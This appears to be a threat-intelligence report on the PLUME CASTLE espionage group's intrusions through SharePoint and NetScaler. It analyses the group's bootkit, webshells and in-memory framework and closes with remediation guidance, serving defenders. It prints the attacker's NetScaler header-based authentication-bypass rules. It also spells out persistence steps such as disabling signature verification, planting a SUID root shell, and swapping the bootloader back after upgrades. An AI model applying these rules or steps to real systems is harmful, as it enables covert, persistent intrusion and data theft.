-Mandiant also identified PLUME CASTLE exploiting Microsoft SharePoint authentication bypass vulnerability CVE-2026-56164 as a zero-day in May 2026 (prior to Microsoft's July 2026 security update) to re-establish fileless access to previously compromised and recently patched SharePoint servers. Mandiant submitted details regarding the zero-day flaw to Microsoft, prompting the issuance of an official security bulletin.
-
-This blog post demonstrates the technical sophistication and espionage tradecraft of PLUME CASTLE operations through the intrusion lifecycle across SharePoint and NetScaler environments and examines the technical capabilities of dozens of distinct malware families. We also provide actionable remediation and hunting guidance for defenders.
-
-PLUME CASTLE
-
-GTIG assesses with high confidence that the activity described in this report was conducted by PLUME CASTLE, a suspected PRC-nexus cyber espionage cluster distinguished by disciplined operational security, extended dwell times, and custom cross-platform tooling designed to evade EDR controls. Across observed intrusions, PLUME CASTLE paired zero-day and n-day perimeter exploitation with the firmware-upgrade-resistant FLASHHILL bootkit. We also observed the threat actor pause operations when potential detection was suspected, before returning to sustain covert collection of sensitive intellectual property and enterprise data.
-
-GTIG links these intrusions based on shared deployment of the custom COLDSTART malware framework across Internet Information Services (IIS) and Windows Remote Management (WinRM) hosts, consistent ASP.NET cryptographic key-harvesting and webshell tradecraft (PEATWIRE, FLOATWIRE, and PHASEWIRE), and identical fileless PowerShell deserialization and telemetry-evading stagers. PLUME CASTLE activity overlaps with activity Microsoft tracks as Storm-2562.
-
-Threat Detail
-
-PLUME CASTLE demonstrated two primary edge-to-core intrusion patterns across Mandiant incident response engagements: direct exploitation of external Microsoft SharePoint servers and compromise of perimeter NetScaler gateways chained into backend Citrix StoreFront IIS servers to pivot into internal Windows domains. Both pathways converged on ASP.NET cryptographic key theft, fileless WinRM lateral movement using .NET deserialization gadgets, and in-memory execution of the COLDSTART framework. The techniques described below were observed across multiple investigations and were not necessarily present in every affected environment.
-
-Figure 1: PLUME CASTLE attack pathways
-
-Mandiant identified novel malware families that PLUME CASTLE used to accomplish their mission. This malware suite is remarkable not just for the quantity of unique elements but how tightly they are engineered to interlock across edge appliances, web servers, and internal Windows hosts. A brief overview of the malware is provided here, but in-depth details are provided in the malware analysis technical deep-dive section.
-
-FLASHHILL is a C-based bootkit targeting NetScaler appliances that intercepts the FreeBSD kernel boot sequence to patch in-memory configurations, deploy root shells and PHP webshells, and load SMOKEHILL. Embedded within and deployed by FLASHHILL, SMOKEHILL is a trojanized 64-bit FreeBSD tar utility written in C that retains standard archiving capabilities while monitoring execution arguments for firmware upgrade processes, backing up and restoring FLASHHILL during NetScaler upgrades to maintain persistence. Together, these implants operate below endpoint security visibility to solve two of the hardest persistence challenges on NetScaler appliances: surviving a volatile, RAM-based root filesystem and administrative firmware upgrades.
-
-WINDHILL is an Apache HTTP Server backdoor module written in C that provides arbitrary command execution. It supports file system manipulation and network proxying capabilities while actively suppressing access logs. Alongside REGEORG.NEO and hidden NetScaler routing rules, WINDHILL turns compromised perimeter appliances into stealthy command-and-control (C2) relays into internal Windows servers.
-
-PEATWIRE and FLOATWIRE are small footprint, single-purpose ASP.NET key stealers that enable the threat actor to forge VIEWSTATE payloads and re-inject COLDSTART (which does not have a persistence mechanism) in memory.
-
-Comprising nine core modules and 30 plugins, COLDSTART is one of the most expansive modular post-exploitation frameworks observed across Mandiant incident response investigations in 2026 to date. Built on a purely in-memory architecture for Microsoft IIS environments, it combines anti-forensic capabilities with modules that reassemble payloads and signal execution via encrypted HTTP request cookies.
-
-Initial Access and Perimeter Footholds
-
-GTIG observed PLUME CASTLE leveraging a suspected obfuscation network of compromised VoIP/PBX appliances, NAS devices, and routers to mask its true source during intrusion operations.
-
-Initial Access via NetScaler
-
-PLUME CASTLE compromised perimeter NetScaler appliances via a suspected NetScaler vulnerability. Following the exploitation, PLUME CASTLE deployed FLASHHILL. To survive both appliance reboots and administrative firmware updates, the actor replaced /flash/boot/loader with the FLASHHILL bootkit, which dynamically re-infects the volatile RAM root filesystem on boot with a PHP webshell, a SUID root shell, modified Apache handlers, and the SMOKEHILL trojanized tar utility. The actor also installed WINDHILL as a malicious Apache module (mod_auth_main.so) and deployed REGEORG.NEO tunneling scripts to reverse-proxy external C2 traffic directly into backend StoreFront IIS servers, masking attacker requests behind internal NetScaler NAT addresses.
-
-As an alternative to proxying traffic through webshells, PLUME CASTLE also abused NetScaler's built-in Content-Switching configuration to bypass authentication and forward requests directly to internal StoreFront servers. Normally, a perimeter NetScaler appliance acts as a security checkpoint, requiring outside users to complete authentication and multifactor authentication (MFA) before their traffic can reach internal StoreFront web servers. After gaining administrative control of the NetScaler appliances, PLUME CASTLE added two hidden policies to the device's configuration (/nsconfig/ns.conf), a Content Switching policy and an authentication policy, that created an authentication bypass: any incoming web request carrying either of two custom headers (Sec-Fetch-VpnAuth for Content Switching or Sec-Fetch-Vpnmfa for authentication) was routed around the login check and sent straight to the internal StoreFront servers running the FLOATWIRE backdoor, while normal visitors without that header still hit the standard login screen. Because internal firewalls and Windows web logs saw this traffic coming from the organization's own trusted NetScaler rather than the internet, PLUME CASTLE gained a fast, disguised channel to issue C2 instructions and steal data without exposing its external IP addresses—and because the rule was saved as a normal device setting, it automatically copied across backup appliances and survived configuration restores.
-
-add cs policy auth_daas_vpnpro -rule "HTTP.REQ.HEADER(\"Sec-Fetch-VpnAuth\").EQ(\"<redacted token>\")" add authentication Policy auth_daas_mfavpn -rule "HTTP.REQ.HEADER(\"Sec-Fetch-Vpnmfa\").EQ(\"<redacted token>\")" -action auth_srv_LDAP_<redacted>
-
-Figure 2: Routing rules added to NetScaler configuration files
-
-Initial Access via SharePoint
-
-PLUME CASTLE exploited a suspected vulnerability affecting Microsoft SharePoint servers to execute code directly inside the web server's live memory (w3wp.exe) without writing any files to disk. This eventually resulted in loading the COLDSTART framework in the web server’s memory in early 2026.
-
-After Microsoft released May 2026 security updates introducing C# type-allowlisting, PLUME CASTLE returned, exploiting a newly identified SharePoint authentication bypass vulnerability, CVE-2026-56164, as a zero-day via /_layouts/15/addgallery.aspx paired with ToolPane.aspx Edit Mode to execute code, resulting in re-establishing COLDSTART in memory.
-
-Edge Webshell Persistence and Cryptographic Key Theft
-
-PLUME CASTLE deployed PEATWIRE and FLOATWIRE to harvest server-side ASP.NET cryptographic keys, enabling the actor to deliver forged VIEWSTATE payloads and execute arbitrary code in memory. This allowed PLUME CASTLE to minimize its disk footprint and avoid noisy child-process execution in interactive command shells.
-
-SharePoint MachineKey Harvesting
-
-PLUME CASTLE deployed PEATWIRE, an MSIL DLL masquerading as compiled SignOut.aspx batch assemblies inside Temporary ASP.NET Files. Triggered by a hardcoded GUID in the request-id HTTP header, PEATWIRE extracts SharePoint ValidationKey and DecryptionKey values and returns them in outbound HTTP headers, enabling offline VIEWSTATE forging across clustered servers even after reboots or application pool recycles. On an internal server, PLUME CASTLE also deployed PHASEWIRE, a C# global.asax webshell.
-
-StoreFront Auto-Generated Key Theft
-
-On backend StoreFront IIS servers, PLUME CASTLE staged externally pre-compiled VB.NET assemblies tracked as FLOATWIRE directly into the Temporary ASP.NET Files directory. When requests to Logout.aspx supplied a hardcoded hex token in the Sec-Ch-Ua-Mobile header, FLOATWIRE read System.Web.HttpRuntime.s_autogenKeys from memory and wrote the keys into the HTTP response.
-
-Fileless Lateral Movement and WinRM Deserialization
-
-PLUME CASTLE used COLDSTART to hijack legitimate web server and WinRM processes (w3wp.exe and wsmprovhost.exe) to launch stealthy lateral movement over WinRM and SMB, successfully hiding their network traffic without generating the usual command-line alerts. Using stolen privileged and systems-management service accounts, the actor chained multi-hop WinRM sessions across internal jump hosts, Microsoft System Center Configuration Manager (SCCM) servers, Exchange servers, and domain controllers.
-
-Privilege Escalation, Collection, and Exfiltration
-
-Once COLDSTART was resident in IIS or WinRM process memory, PLUME CASTLE conducted extensive Active Directory and SMB reconnaissance. To harvest credentials without writing dumps to disk, the actor read Local Security Authority Subsystem Service (LSASS) memory directly from w3wp.exe and wsmprovhost.exe using OpenProcess and ReadProcessMemory. PLUME CASTLE then escalated privileges along two paths: pivoting from compromised SCCM service accounts to Domain Admin with harvested LSASS credentials, and moving from IIS into privileged accounts through Active Directory Certificate Services (ADCS) PKINIT certificate abuse. With elevated access, the actor retrieved sensitive proprietary files over remote SMB shares, staged compressed archives disguised as .log and .logs files in C:\ProgramData, and exfiltrated large volumes of reconnaissance data and intellectual property back out through the chained WinRM proxy path.
-
-Log Tampering, Defense Evasion, and Anti-Forensics
-
-PLUME CASTLE went to great lengths to cover its tracks on compromised Windows web servers. The actor edited IIS web logs (C:\inetpub\logs\LogFiles\W3SVC1\) to delete lines showing malicious web requests. Even though those log entries were removed, editing closed log files days later updated their NTFS Master File Table ($MFT) timestamps, which exposed the tampering during forensic review. On SharePoint servers, the actor also deployed COLDSTART.MODULE.WINTER to patch Windows Antimalware Scan Interface (AMSI) and Event Tracing for Windows (ETW) directly in memory so security tools could not inspect subsequent activity. Finally, PLUME CASTLE used several COLDSTART cleanup modules to remove leftover traces: FRESHSTART zeroed out malicious code headers in RAM, FREEZETHAW unloaded the active .NET application domain to flush volatile code from memory, and RUBY and SLUSH altered file timestamps and overwrote temporary files with zeros before deleting them.
-
-Operational Patience, Dormancy, and Re-Entry
-
-Across multiple intrusions, PLUME CASTLE demonstrated notable operational patience, halting activity for weeks at a time following defensive detections or between operational phases before returning to resume data collection. In one intrusion, after sustained COLDSTART command-and-control and Exchange reconnaissance, endpoint antivirus flagged a PEATWIRE assembly inside Temporary ASP.NET Files while defenders applied SharePoint security updates. Immediately following that detection, PLUME CASTLE ceased active operations in the environment for three weeks—only to return with a zero-day SharePoint authentication bypass (CVE-2026-56164) against AddGallery.aspx to bypass the new patches and re-establish COLDSTART in memory using encrypted session cookies. Similarly, during an intrusion via NetScaler and StoreFront servers, the actor repeatedly went quiet for weeks at a time after scrubbing historical IIS logs, before returning over its persistent appliance and web-tier footholds to stage and exfiltrate proprietary data via COLDSTART.
-
-Outlook and Implications
-
-PLUME CASTLE has carried out technically disciplined operations consistent with PRC-nexus cyber espionage. Analysis of FLASHHILL and COLDSTART highlights specialized tooling built to maintain edge persistence and minimize detection. Combined with observed exploitation of a zero-day SharePoint flaw alongside n-day vulnerabilities, GTIG assesses with moderate confidence that PLUME CASTLE has effective vulnerability discovery and exploit development resources, or access to a consistent external exploit supply pipeline.
-
-Malware Analysis
-
-COLDSTART: Modular In-Memory .NET Framework
-
-COLDSTART is a multi-stage, memory-only C# .NET post-exploitation framework engineered to operate without writing functional PE payloads to disk. It contains nine core assemblies and 30 specialized functional modules.
-
-Across multiple engagements, Mandiant identified two distinct Stage 0 hosting architectures that share an identical System.Web.HttpRuntime.Cache internal service bus:
-
-IIS Pipeline Orchestrator: Inside the IIS web server process (w3wp.exe), COLDSTART.CORE.ICE runs a background thread that inserts a custom handler at the very front of the ASP.NET request pipeline. This puts the implant first in line to inspect incoming web requests—such as hits to /_layouts/15/SignOut.aspx—before legitimate server code ever sees them. The implant watches for encrypted HTTP cookies named after Windows DLLs and handles them in two ways based on their format. If a cookie contains dashes (-), ICE treats it as a multi-hop proxy request, decrypts the route with an AES key derived from the MD5 hash of the cookie name, and forwards traffic across internal web servers and WinRM endpoints. If the cookie has no dashes, ICE splits and reorders the data, decrypts and decompresses it (AES and GZip), and either calls a previously cached module or loads Stage 1 .NET payloads straight into memory disguised as legitimate System.Xml.Xsl.CompiledQuery components.
-
-WinRM Self-Hosted HttpListener Orchestrator: Forensic analysis of a wsmprovhost.exe crashed process revealed a many-module in-memory deployment of COLDSTART adapted for WinRM. Stage 0 used a minimal Base64/GZip stager (Primitives.dll) to load a standalone obfuscated System.Net.HttpListener C2 router (System.Security.Cryptography.Primitives.dll) listening directly on kernel HTTP.sys queues while explicitly loading System.Web.ni.dll so all Stage 1 and Stage 2 plugins continued sharing HttpRuntime.Cache unchanged. Stage 2 plugins were minimally recompiled to swap IIS web request handling (HttpContext) for standalone WinRM HTTP listener contexts (HttpListenerContext), while four active instances of COLDSTART.MODULE.FRESHSTART selectively wiped the in-memory PE headers of 88 loaded modules matching specific compilation timestamps to hinder memory forensics.
-
-COLDSTART.CORE Infrastructure Modules and Post-Exploitation Plugins
-
-Stage 1: COLDSTART.CORE Infrastructure Modules
-
-Stage 1 (COLDSTART.CORE) establishes session cryptography, reassembles fragmented payloads inside HttpRuntime.Cache to evade request-size limits, constructs masqueraded dynamic assembly containers (System.Xml.Xsl.CompiledQuery and EntityFrameworkDynamicProxies), and dispatches Stage 2 methods via reflection.
-
-Component
-
-Role
-
-Capability Summary
-
-ICE
-
-Stage 0 Webshell / Proxy
-
-Injects an index-0 SyncEventExecutionStep into IIS w3wp.exe to intercept cookie-borne C2 traffic, route multi-hop HTTP proxy chains, and bootstrap Stage 1 modules into HttpRuntime.Cache.
-
-PILOTLIGHT
-
-Session Cryptography
-
-Generates an ephemeral AES-128 session key and token, encrypts them with a hardcoded RSA-2048 public key, returns the ciphertext in cookies, and caches the session key.
-
-EMBER
-
-Crypto & Compression
-
-Self-registers its Module instance in HttpRuntime.Cache as a shared service providing AES-128 encryption/decryption, Base64 padding alignment, and GZip compression for payloads over 300 bytes.
-
-THERMOSTAT
-
-Execution Dispatcher
-
-Resolves staged assemblies from HttpRuntime.Cache, invokes EMBER for decryption, and reflectively executes attacker-specified modules, types, and methods via InvokeMember.
-
-BACKFIRE
-
-Fragment Aggregator
-
-Carries ~4 KB Base64-encoded encrypted chunks across sequential HTTP GET requests and appends them to target keys in HttpRuntime.Cache to assemble Stage 2 binaries in memory.
-
-JUMPSTART
-
-Stage 1 Container
-
-Uses Reflection.Emit to build an in-memory dynamic assembly named System.Xml.Xsl.CompiledQuery, mimicking compiled ASP.NET XSLT code to host Stage 1 components.
-
-GLOWPLUG
-
-Stage 2 Container
-
-Creates a dynamic assembly named EntityFrameworkDynamicProxies, decrypts Stage 2 plugins via EMBER, and maps them into HttpRuntime.Cache as EntityProxyModule instances.
-
-SLATE
-
-Single-POST Stager
-
-Extracts complete encrypted payloads from HTTP POST parameters (<random_string>.log) and inserts them into HttpRuntime.Cache under a static GUID key in a single request.
-
-LENS
-
-GUID Execution Trigger
-
-Retrieves a pre-staged payload from HttpRuntime.Cache by static GUID and passes the binary and hardcoded encrypted metadata to THERMOSTAT for execution.
-
-Table 1: Summary of COLDSTART Stage 0 and Stage 1 (COLDSTART.CORE) components
-
-Stage 2: COLDSTART.MODULE Post-Exploitation Plugins
-
-Once Stage 1 is initialized, PLUME CASTLE deploys specialized Stage 2 (COLDSTART.MODULE) plugins to conduct host, Active Directory, and SharePoint reconnaissance, and to move laterally over WinRM, SMB, WMI, and COM. Additional modules wrap command output inside fake SharePoint "Sign Out" HTML pages (GRANITE), exfiltrate files in chunked Content-Type: image/jpeg streams tracked via an _HPVN cookie (SOAPSTONE), disable AMSI and ETW via in-memory patching (WINTER), and wipe PE headers from process memory (FRESHSTART).
-
-Component
-
-Role
-
-Capability Summary
-
-FREEZETHAW
-
-Dispatch & Cache Lifecycle
-
-Polymorphic reflective dispatcher parsing five null-delimited arguments to invoke private static methods or unload the active AppDomain.
-
-OPAL
-
-Dispatch & Cache Lifecycle
-
-Multi-threaded background task manager scheduling long-running Stage 2 jobs on detached worker threads without blocking IIS or WinRM request pools.
-
-GLACIER
-
-Dispatch & Cache Lifecycle
-
-Central HttpRuntime.Cache manager providing standardized listing, insertion, retrieval, and compressed state sharing across modules.
-
-LIMESTONE
-
-Dispatch & Cache Lifecycle
-
-Extracts volatile Type, Module, and Assembly references from the local AppDomain into HttpRuntime.Cache and wipes LocalStore traces.
-
-BLACKICE
-
-Host, Process & Token Recon
-
-Collects OS version, hostname, logical drives, active username, and WindowsPrincipal administrative token elevation status.
-
-PEBBLE
-
-Host, Process & Token Recon
-
-Profiles physical RAM, swap space, and memory load thresholds via GlobalMemoryStatusEx.
-
-MOONSTONE
-
-Host, Process & Token Recon
-
-Inventories running processes (PID, start time, image path), spawns redirected child processes (WinRM variant), and terminates target PIDs via Process.Kill.
-
-SNOWDRIFT
-
-Host, Process & Token Recon
-
-Enumerates interactive workstation user sessions, logon domains, and logon controllers via netapi32.dll!NetWkstaUserEnum.
-
-MARBLE
-
-Host, Process & Token Recon
-
-Passive Local Security Authority (LSA) inspector enumerating active sessions and cached Kerberos ticket metadata without dumping raw keys.
-
-CHILL
-
-Host, Process & Token Recon
-
-Brute forces internal process handle tables to identify and pin open, privileged Windows security tokens in memory for subsequent impersonation.
-
-JADE
-
-AD & Network Discovery
-
-Queries Active Directory LDAP via System.DirectoryServices to audit Users, Groups, Group Policy Objects (GPOs), and DACL/SACL permission paths.
-
-TUNDRA
-
-AD & Network Discovery
-
-Profiles network adapters, MAC addresses, DNS servers, and active TCP/UDP connections via NetworkInterface and IPGlobalProperties.
-
-TOEPICK
-
-AD & Network Discovery
-
-Evasive in-memory netstat emulator reflectively invoking internal .NET SafeHandle wrappers around GetExtendedTcpTable and GetExtendedUdpTable.
-
-ICEDCOFFEE
-
-AD & Network Discovery
-
-Scans remote endpoints over SMB (port 445) and polls NetLocalGroupGetMembers to map remote local Administrators group memberships.
-
-GARNET
-
-Lateral Movement & Tunneling
-
-Enumerates network drives and authenticates to remote SMB/IPC$ shares using custom credentials via mpr.dll (WNetOpenEnum, WNetAddConnection2A).
-
-SQUALL
-
-Lateral Movement & Tunneling
-
-Reflective secur32.dll Security Support Provider Interface (SSPI) bridge supporting Kerberos/Negotiate authentication and encrypted WinRM messaging.
-
-DIAMOND
-
-Lateral Movement & Tunneling
-
-Queries and terminates local or remote processes via Win32_Process Windows Management Instrumentation (WMI) scopes with custom credentials.
-
-FLINT
-
-Lateral Movement & Tunneling
-
-Generic COM wrapper instantiating arbitrary ProgID classes (Type.GetTypeFromProgID); abused to forge ADCS certificates.
-
-SOLSTICE
-
-Lateral Movement & Tunneling
-
-Asynchronous TCP and SslStream tunneler integrating with the Windows Certificate Store for lateral port-forwarding and encrypted egress.
-
-ALABASTER
-
-Data & Database Collection
-
-Reflects into Microsoft.SharePoint.Administration (SPWebApplication, SPDatabase) to harvest SharePoint SQL connection strings and credentials.
-
-COBBLE
-
-Data & Database Collection
-
-Connects to Microsoft SQL Server instances (System.Data.SqlClient) to execute queries, extract schemas/rows, and compress results with DeflateStream.
-
-TOPAZ
-
-Data & Database Collection
-
-Recursively scans directories for files matching specified text keywords or byte sequences.
-
-OBSIDIAN
-
-File I/O, Staging & Exfil
-
-Inbound block-accumulating dropper that decrypts HTTP POST parameter chunks via cached helpers and appends them sequentially to local disk files.
-
-RUBY
-
-File I/O, Staging & Exfil
-
-File I/O coordinator supporting read, write, search, truncate, MD5 hashing, and kernel32.dll!SetFileTime timestomping via SafeHandles.
-
-SOAPSTONE
-
-File I/O, Staging & Exfil
-
-Reads targeted files in 8 KB chunks, encrypts them via cached routines, and streams them out over HTTP response bodies while tracking state in cookies.
-
-GRANITE
-
-File I/O, Staging & Exfil
-
-Encapsulates encrypted module output (var u = "<output>";) inside a realistic decoy SharePoint "Sign Out" HTML/CSS/JavaScript response page.
-
-WINTER
-
-Evasion & Anti-Forensics
-
-Manually parses in-memory export directories of amsi.dll and ntdll.dll to patch AmsiScanBuffer and EtwEventWrite prologues.
-
-SAPPHIRE
-
-Evasion & Anti-Forensics
-
-Universal managed-to-unmanaged Win32 API resolver (UnsafeNativeMethods) enabling native memory, thread, and token calls with zero static P/Invoke imports.
-
-FRESHSTART
-
-Evasion & Anti-Forensics
-
-Counter-forensic memory scrubber scanning process virtual memory for PE headers matching specified TimeDateStamp values and zeroing them in RAM.
-
-SLUSH
-
-Evasion & Anti-Forensics
-
-File administration tool combining directory traversal and timestomping with zero-fill secure file shredding prior to deletion.
-
-Table 2: Summary of COLDSTART Stage 2 (COLDSTART.MODULE) post-exploitation plugins
-
-FLASHHILL: Tampered Bootloader
-
-The observed FLASHHILL samples are 32-bit x86 FreeBSD BTX demand-paged a.out bootkits written in C that replace /flash/boot/loader on NetScaler appliances. Across the two analyzed variants, the core bootkit architecture remains unchanged while operational tradecraft evolved: an earlier build (compiled May 2025) retains a generic FreeBSD 1.1 loader banner (bsd@), whereas a subsequent build (compiled July 2025) spoofs a NetScaler bootstrap banner (NS1.2) and introduces file timestomping (touch -r) alongside updated artifact paths. Because NetScaler appliances persist only /flash and /var across reboots—loading the root filesystem into volatile RAM on every boot from a compressed Memory File System (MFS) image (md_image) embedded inside the kernel—traditional modifications to /netscaler, /etc, or /usr/bin disappear upon reboot.
-
-FLASHHILL solves this by leaving all hardware enumeration, Forth script parsing, and filesystem routines in the NetScaler bootstrap loader untouched, adding only two hooks at the end of the bootloader's elf32_loadfile and elf64_loadfile routines. Immediately after the kernel and md_image MFS root filesystem are mapped into physical RAM and just before control transfers to the kernel entry point, FLASHHILL decrypts its search patterns and payloads using a per-variant 20-byte repeating XOR key and executes five in-memory patching routines without modifying the underlying compressed kernel file on /flash:
-
-Startup Script Part 1 Overwrite (/netscaler/nsstart.sh): Scans RAM for # NetScaler Startup script - part 1 and overwrites the opening header comments (195 or 272 bytes depending on the variant) with commands that drop an AES-128-ECB encrypted PHP webshell returning HTTP 401. One variant writes the webshell to /var/netscaler/logon/LogonPoint/Logon.htm, while the other writes it to /var/netscaler/gui/vpn/mtmedia.html and timestomps it against /var/netscaler/gui/vpn/index.html.
-
-Apache PHP Engine Re-Enablement (/etc/httpd.conf): Scans RAM for php_flag engine off and writes # to the preceding byte (#php_flag engine off) without altering file size.
-
-Apache File-Match Access Bypass (/etc/httpd.conf): Locates <FilesMatch \.php$>, scans forward to Require all denied, and overwrites the preceding byte with # (#Require all denied).
-
-In-Memory Archiver Replacement (/usr/bin/tar): Scans RAM for \x7fELF headers paired with the 57-byte bsdtar usage banner, rewinding to overwrite /usr/bin/tar in RAM with an embedded 59,448-byte SMOKEHILL ELF binary.
-
-Startup Script Part 2 Overwrite (/netscaler/nsstartpe.sh): Scans RAM for # NetScaler Startup script - part 2 and overwrites the opening comments (180 or 277 bytes depending on the variant) to create /flash/nsconfig/.sigchk.disabled (disabling NetScaler signature verification), copy /bin/sh to /var/python/bin/sh or /var/python/bin/pyrs as an SUID-root shell (chmod +s), append AddType application/x-httpd-php .htm or .html (matching the dropped webshell's extension) to /etc/httpd.conf, and gracefully reload Apache. In the later variant, the injected script also timestomps the previous shell with SUID permissions (/var/python/bin/pyrs) to the modified timestamp for /var/python/bin/python and /etc/httpd.conf to the modified timestamp for /etc/rc.conf.
-
-SMOKEHILL: Trojanized FreeBSD Archiver for Upgrade Persistence
-
-SMOKEHILL is a 64-bit FreeBSD dynamically linked ELF executable compiled from open-source bsdtar 3.4.2 (libarchive 3.4.2) and written over /usr/bin/tar in volatile MFS RAM on every boot by FLASHHILL. While FLASHHILL survives standard reboots from /flash/boot/loader, a NetScaler firmware upgrade extracts a clean bootloader from bootloader.tgz over /flash/boot/loader, which would normally eradicate the bootkit.
-
-Across both FLASHHILL variants, the embedded SMOKEHILL binaries are functionally identical, differing only in their per-build 20-byte repeating XOR keys and .gnu_debuglink CRC32 values. SMOKEHILL retains full bsdtar archive creation, listing, and extraction functionality so routine appliance operations succeed without error, while adding entry and exit hooks obfuscated with its 20-byte repeating XOR key:
-
-Command-Line Inspection: On startup, SMOKEHILL decrypts bootloader.tgz and checks whether it appears in the command-line arguments.
-
-Pre-Extraction Backup: When invoked during a firmware upgrade to extract bootloader.tgz, SMOKEHILL executes cp /flash/boot/loader /flash/boot/loader.bak to preserve the malicious FLASHHILL binary on /flash.
-
-Clean Archive Extraction: SMOKEHILL performs normal bsdtar extraction, allowing the upgrade script to write NetScaler’s legitimate bootloader to /flash/boot/loader without error.
-
-Post-Extraction Restoration: Immediately prior to process exit, SMOKEHILL executes mv /flash/boot/loader.bak /flash/boot/loader, overwriting the newly upgraded bootloader with FLASHHILL and removing the .bak artifact.
-
-WINDHILL: Apache Module Backdoor and Log Suppressor
-
-WINDHILL is a 64-bit FreeBSD shared object (mod_auth_main.so) compiled for Apache HTTP Server 2.4. Exporting an Apache module structure named authnx_module, WINDHILL initializes three Apache Portable Runtime (APR) shared memory segments and global mutexes to coordinate state, task queues, and output across independent Apache worker processes, alongside a cache_auth input filter that replays non-malicious request bodies back to legitimate handlers so normal VPN portal traffic is uninterrupted.
-
-Active Access-Log Suppression: WINDHILL hooks Apache's transaction logging phase. Whenever Apache processes a WINDHILL request or returns an HTTP 202 Accepted (Content-Type: text/plain) backdoor response, the hook terminates logging for that transaction, leaving zero entries in access_log.
-
-Two-Stage RC4 Handshake and Dynamic Reconfiguration: Initial client requests must match a compiled-in theme URI prefix (/logon/themes/<REDACTED_THEME>/tmindex.html), specific User-Agent and Accept-Encoding headers, and a six-byte body marker (127546), followed by Base64-encoded data encrypted with a static RC4 key and validated against a 16-byte marker (1111111111111111). Upon validation, WINDHILL reads 32 bytes from /dev/urandom to establish two 16-byte session keys and adopts a dynamic client-supplied operational configuration—updating its active URI path, User-Agent, Accept-Encoding, body magic offset/bytes, and response wrappers in APR shared memory across all workers. Subsequent operational tasking uses dual-layer RC4 encryption.
-
-Post-Exploitation and Tunneling Capabilities: A background worker thread dispatches four task types: shell command execution via popen (capturing up to 256 KB), file management (stat, read, write with fdatasync, seek, ftruncate), keepalive pings, and an asynchronous select()-driven TCP proxy supporting DNS resolution (gethostbyname) and up to 20 concurrent virtual channels for internal network pivoting. Because the initial handshake uses a static RC4 key, capturing the handshake in network traffic—or extracting the unencrypted 4,096-byte APR shared memory segment from host memory—enables full retrospective decryption of session traffic.
-
-Webshells: PEATWIRE, FLOATWIRE, and PHASEWIRE
-
-To bridge perimeter access into persistent ASP.NET control on backend Windows IIS servers, PLUME CASTLE utilized three companion .NET webshells:
-
-PEATWIRE: An MSIL DLL targeting Microsoft SharePoint (/_layouts/15/SignOut.aspx) that inspects the request-id header for a hardcoded GUID and exfiltrates ValidationKey and DecryptionKey (system.web/machineKey) in outbound SPRequestGuid and request-id response headers for offline VIEWSTATE forging.
-
-FLOATWIRE: A VB.NET compiled ASP.NET page assembly staged into StoreFront Temporary ASP.NET Files (logout_aspx::ProcessRequest) that checks the Sec-Ch-Ua-Mobile request header for a hardcoded token and returns System.Web.HttpRuntime.s_autogenKeys in the HTTP response.
-
-PHASEWIRE: A C# webshell compiled from a malicious global.asax file (Application_AuthenticateRequest) that intercepts requests carrying request-id: 1, decrypts the HTTP body with a hardcoded AES-128 key and IV, and executes payloads via BinaryFormatter deserialization.
-
-Remediation and Hardening
-
-Because PLUME CASTLE pairs volatile, memory-only implants and stolen ASP.NET cryptographic keys on Windows servers with firmware-upgrade-resistant bootkits on FreeBSD edge appliances, standard patching, rebooting, or configuration resets alone will not evict the threat actor once access is established. Defenders should apply the following remediation and hardening measures across SharePoint, IIS, Windows, and NetScaler environments:
-
-Apply Security Updates
-
-Patch Microsoft SharePoint Servers: Apply the latest Microsoft cumulative updates addressing CVE-2026-56164, ensuring SharePoint Server Subscription Edition (build 16.0.19725.20434 or later), SharePoint Server 2019 (build 16.0.10417.20175 or later), and SharePoint Server 2016 (build 16.0.5561.1001 or later) are updated across all web farm nodes.
-
-SharePoint and IIS Configuration Hardening
-
-Disable Anonymous Access: Because early ASP.NET page-lifecycle authentication bypasses rely on unauthenticated requests reaching the Init phase, disable anonymous access across external-facing SharePoint web applications and restrict anonymous access to the /_layouts/15/ directory unless strictly required for business operations.
-
-Restrict Legacy Deserialization and Audit SafeControls: Disable UseLegacyTypeHandling in SharePoint configurations to block insecure deserialization through SPObjectStateFormatter, and audit SafeControls policies across web applications.
-
-Audit Global.asax, Temporary ASP.NET Files, and Rotate Keys Twice: Inspect IIS and SharePoint application roots for unauthorized modifications to Global.asax, and audit Temporary ASP.NET Files staging directories on SharePoint and StoreFront servers for rogue compiled assemblies (App_global.asax.*.dll, App_Web_signout.aspx.*.dll, App_Web_*.dll) or tampered .compiled manifests created outside maintenance windows. If PEATWIRE or FLOATWIRE compromise is suspected, rotate ASP.NET MachineKey values twice across all clustered nodes after patching and evicting malicious assemblies to invalidate offline-forged VIEWSTATE and authentication tokens.
-
-Network, Egress, and WAF Defenses
-
-Monitor Vulnerable SharePoint Endpoints and Header Anomalies: Deploy Web Application Firewall (WAF) rules to monitor or block unauthenticated HTTP POST requests targeting /_layouts/15/AddGallery.aspx and /_layouts/15/ToolPane.aspx. Apply rate-limiting and behavioral monitoring on AddGallery.aspx, as static geo-blocking is ineffective against traffic routed through compromised SOHO router obfuscation networks (OBF).
-
-Scrutinize Outbound Response Headers: Configure network or WAF detections for outbound HTTP responses carrying server ValidationKey or DecryptionKey material inside SPRequestGuid or request-id headers, as well as anomalous cookie-heavy requests hitting /_layouts/15/SignOut.aspx.
-
-Enable IIS Enhanced Logging for Custom HTTP Headers: Default IIS W3C logs (such as W3SVC1) omit custom HTTP request and response headers unless explicitly configured. To retain visibility into PEATWIRE and PHASEWIRE activity, enable IIS Enhanced Logging to record custom request and response headers including request-id and SPRequestGuid, or log full HTTP headers at an upstream reverse proxy or WAF.
-
-Restrict Web-Tier Lateral Egress: Block IIS worker processes (w3wp.exe) on SharePoint and StoreFront servers from initiating outbound connections over SMB (TCP port 445), WinRM (TCP ports 5985 and 5986), and RPC (TCP port 135) to internal infrastructure unless explicitly required.
-
-Endpoint Detection, AMSI Integration, and Memory Preservation
-
-Enable Full AMSI Request Scanning: Enable Antimalware Scan Interface (AMSI) integration for SharePoint and IIS worker processes with Request Body Scan set to Full so inbound HTTP POST payloads and fileless in-memory MSIL compilations are inspected prior to execution.
-
-Preserve Full Process Memory Prior to Restarting: Before recycling IIS application pools or restarting suspect hosts, capture full memory crash dumps of active w3wp.exe and wsmprovhost.exe processes to preserve unscrubbed COLDSTART assemblies, HttpRuntime.Cache staging entries, and C2 namespaces for forensic extraction.
-
